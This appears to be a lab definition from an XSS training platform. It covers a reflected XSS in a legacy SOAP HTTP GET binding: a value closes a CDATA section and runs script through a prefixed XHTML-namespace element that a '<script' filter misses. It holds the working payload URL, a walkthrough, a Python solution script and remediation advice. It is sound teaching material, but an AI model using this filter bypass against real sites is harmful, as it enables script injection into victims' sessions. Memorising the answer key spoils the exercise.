@@ -1,0 +1,248 @@
+id: soap-status-httpget-cdata
+order: 68
+title: The legacy HTTP GET binding echoes into CDATA
+category: soap-api
+technique: reflected
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/StatusSync
+  docs: /soap/StatusSync?wsdl
+difficulty: very-hard
+summary: The carriers' monitoring tools ask StatusSync for the status of a component; the service also keeps an old binding.
+description: |
+  **StatusSync** answers the status of the platform's components for the carriers' monitoring tools, over SOAP 1.1
+  and 1.2. Whatever a client sends that ends up in an answer is kept in a section that is "never markup", and
+  values with scripts or event handlers are refused.
+
+  Send **Priya Shah** a link that makes script run on NexaConnect when she opens it.
+application:
+  feature: StatusSync component status (HTTP GET binding)
+  route: /soap/StatusSync/GetComponentStatus
+  method: GET /soap/StatusSync/GetComponentStatus?Component=… (text/xml answer, rendered by the browser)
+vulnerable_input:
+  source: Query string of the HTTP GET binding
+  name: Component
+output_context: 'A text/xml document opened in the browser: CDATA section inside the result element'
+sink: unknownComponentXml() in src/soap/status-sync.js — <Component><![CDATA[name]]></Component>
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-91
+    name: XML Injection (aka Blind XPath Injection)
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+learning_objectives:
+- Find a binding in a WSDL that the service page does not mention.
+- End a CDATA section from inside it.
+- Run script in an XML document through an element in the XHTML namespace.
+prerequisites:
+- Completed "Reflected XSS in the SOAP service's operation page".
+- Completed "CDATA past the directory sync's markup check".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya's browser shows the StatusSync answer you sent her.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/soap/StatusSync/GetComponentStatus$
+  route_pattern: ^/soap/StatusSync/GetComponentStatus$
+  victim_steps:
+  - login: victim
+  - goto: '{{deliveredUrl}}'
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-status-httpget-cdata). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-status-httpget-cdata", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/status-sync.js
+  region: lab:soap-status-httpget-cdata
+  vulnerable: An unknown component name is wrapped in a CDATA section as it came (after a filter for <script, event handlers and javascript:). ]]> ends the section, and the browser renders the text/xml answer as an XML document.
+  secure: The name is XML-escaped character data; there is no CDATA section to end.
+  secure_reference: services/app/src/soap/status-sync.js (#region lab:soap-status-httpget-cdata, secure branch)
+  data_flow:
+  - 'Way in: /soap/StatusSync?wsdl has a StatusSyncHttpGet binding (http:binding verb="GET", location /GetComponentStatus)'
+  - 'Source: GET /soap/StatusSync/GetComponentStatus?Component=]]><x:script xmlns:x="http://www.w3.org/1999/xhtml">…</x:script><![CDATA['
+  - 'Filter: /<script|\bon[a-z]+\s*=|javascript\s*:/i — <x:script does not match <script'
+  - 'Sink: <Component><![CDATA[…]]></Component> in a text/xml answer; the browser parses it as XML and runs the XHTML script element'
+  root_cause: |
+    CDATA was used as if it were encoding. A CDATA section ends at the first ]]>, so data inside it can close it. In an
+    XML document any element in the XHTML namespace is HTML, whatever its prefix, so a filter for "<script" misses it.
+  remediation: |
+    Escape character data (&, <, >) instead of wrapping it in CDATA, or split ]]> when CDATA is required. Serve API
+    answers with a type the browser will not render as a document where possible, and add a restrictive CSP.
+hints:
+- Read every binding in the WSDL, not just the SOAP ones.
+- How does a CDATA section end? Can the value end it?
+- The answer is text/xml. Which elements run script in an XML document, and does the prefix matter?
+solution:
+  payload: /soap/StatusSync/GetComponentStatus?Component=%5D%5D%3E%3Cx%3Ascript%20xmlns%3Ax%3D%22http%3A%2F%2Fwww.w3.org%2F1999%2Fxhtml%22%3Ealert(document.domain)%3C%2Fx%3Ascript%3E%3C%21%5BCDATA%5B
+  walkthrough: |
+    1. Read `/soap/StatusSync?wsdl`: besides the SOAP bindings there is `StatusSyncHttpGet` — `http:binding
+       verb="GET"` with `http:operation location="/GetComponentStatus"`, `http:urlEncoded` input, `mime:mimeXml`
+       output.
+    2. `GET /soap/StatusSync/GetComponentStatus?Component=Billing` answers `text/xml` with
+       `<Component><![CDATA[Billing]]></Component>`. `<script>`, `onerror=` and `javascript:` are refused (`400`).
+    3. `]]>` ends the CDATA section. The browser renders the text/xml answer as an XML document, where an element in
+       the XHTML namespace is HTML whatever its prefix — `<x:script>` is not `<script`. Re-open a CDATA section at
+       the end so the document stays well-formed:
+       ```
+       http://localhost:8280/soap/StatusSync/GetComponentStatus?Component=%5D%5D%3E%3Cx%3Ascript%20xmlns%3Ax%3D%22http%3A%2F%2Fwww.w3.org%2F1999%2Fxhtml%22%3Ealert(document.domain)%3C%2Fx%3Ascript%3E%3C%21%5BCDATA%5B
+       ```
+    4. Deliver the link to Priya (victim simulation): the dialog opens on `/soap/StatusSync/GetComponentStatus`.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """The legacy HTTP GET binding echoes into CDATA: solution script.
+
+    StatusSync's WSDL keeps the ASMX HTTP GET binding. For an unknown component the text/xml answer repeats the name
+    in a CDATA section; ]]> ends it, and an element in the XHTML namespace is a script in an XML document."""
+    LAB = 'soap-status-httpget-cdata'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    launch()
+    alex = sign_in('alex.rivera')
+    path = '/soap/StatusSync/GetComponentStatus?Component='
+
+    step('1. The WSDL has a StatusSyncHttpGet binding. An unknown component is echoed in CDATA.')
+    _, h, text, _ = alex.send('GET', path + urllib.parse.quote('Billing'))
+    print('  ', h['Content-Type'], text[text.find('<Component>'):][:60])
+
+    step('2. <script, event handlers and javascript: are refused. A prefixed XHTML script element is not.')
+    status, _, text, _ = alex.send('GET', path + urllib.parse.quote('<script>alert(1)</script>'))
+    print('   <script>:', status, text[:60])
+    name = ']]><x:script xmlns:x="http://www.w3.org/1999/xhtml">alert(document.domain)</x:script><![CDATA['
+    url = ARGS.app.rstrip('/') + path + urllib.parse.quote(name)
+    print('  ', url)
+
+    step('3. Deliver the link to Priya.')
+    hits = run_victim(url)
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  deliver: /soap/StatusSync/GetComponentStatus?Component=%5D%5D%3E%3Cx%3Ascript%20xmlns%3Ax%3D%22http%3A%2F%2Fwww.w3.org%2F1999%2Fxhtml%22%3Ealert(document.domain)%3C%2Fx%3Ascript%3E%3C%21%5BCDATA%5B
